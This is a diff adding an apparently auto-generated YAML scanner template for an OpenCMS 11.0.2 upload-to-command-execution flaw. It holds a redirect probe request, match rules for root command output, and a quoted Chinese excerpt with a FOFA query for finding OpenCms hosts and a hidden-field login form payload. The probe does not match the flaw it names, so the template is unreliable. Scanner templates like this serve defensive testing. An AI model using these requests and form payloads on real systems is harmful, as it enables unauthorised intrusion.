@@ -1,0 +1,138 @@
+Id:
+VulnIde: 'vuln-Tss-5073'
+Name: 'OpenCMS-11.0.2-文件上传到命令执行'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/system/login?loginRedirect=https://google.com'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/85.0.4183.83 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Sec-Fetch-User: ?1
+      Referer: https://vulnerablehost.com/system/login
+      Cookie: JSESSIONID=Valid JSESSIONID authenticated cookie
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】OpenCMS-11.0.2-文件上传到命令执行
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EOpenCMS-11.0.2-文件上传到命令执行%3C/h1%3E
+  %3Ch1%3EOpenCMS 11.0.2 文件上传到命令执行%3C/h1%3E
+  %3Cp%3EFOFA：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eapp="OpenCms/"
+  %3C/pre%3E
+  %3Cp%3E文件上传需要获取管理员的JSESSIONID或者账号密码。%3C/p%3E
+  %3Cp%3ESSRF Exploit.html：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E<html>
+   <body>
+   <script>history.pushState('', '', '/')</script>
+   <form action="https://vulnerablehost.com/system/login" method="POST">
+   <input type="hidden" name="ocUname" value="anything" />
+   <input type="hidden" name="ocPword" value="anything" />
+   <input type="hidden" name="loginRedirect" value="https://google.com" />
+   <input type="submit" value="Submit request" />
+   </form>
+   </body>
+  </html>
+  %3C/pre%3E
+  %3Cp%3E重定向：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /system/login?loginRedirect=https://google.com HTTP/1.1
+  Host: vulnerablehost.com
+  Connection: close
+  Cache-Control: max-age=0
+  Upgrade-Insecure-Requests: 1
+  Origin: https://vulnerablehost.com
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/85.0.4183.83 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/s
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-6809）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106809
+  https://dl.packetstormsecurity.net/2103-exploits/opencms1102-exec.pdf
+  https://www.yuque.com/lemonlove7/wiki/zcwspi
+  https://www.yuque.com/lemonlove7/wiki/zcwspi%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: OpenCMS-11.0.2-文件上传到命令执行
+    Description: |
+      【语料描述】OpenCMS-11.0.2-文件上传到命令执行
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EOpenCMS-11.0.2-文件上传到命令执行%3C/h1%3E
+      %3Ch1%3EOpenCMS 11.0.2 文件上传到命令执行%3C/h1%3E
+      %3Cp%3EFOFA：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eapp="OpenCms/"
+      %3C/pre%3E
+      %3Cp%3E文件上传需要获取管理员的JSESSIONID或者账号密码。%3C/p%3E
+      %3Cp%3ESSRF Exploit.html：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E<html>
+       <body>
+       <script>history.pushState('', '', '/')</script>
+       <form action="https://vulnerablehost.com/system/login" method="POST">
+       <input type="hidden" name="ocUname" value="anything" />
+       <input type="hidden" name="ocPword" value="anything" />
+       <input type="hidden" name="loginRedirect" value="https://google.com" />
+       <input type="submit" value="Submit request" />
+       </form>
+       </body>
+      </html>
+      %3C/pre%3E
+      %3Cp%3E重定向：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /system/login?loginRedirect=https://google.com HTTP/1.1
+      Host: vulnerablehost.com
+      Connection: close
+      Cache-Control: max-age=0
+      Upgrade-Insecure-Requests: 1
+      Origin: https://vulnerablehost.com
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/85.0.4183.83 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/s
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-6809）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-6809)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-6809). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
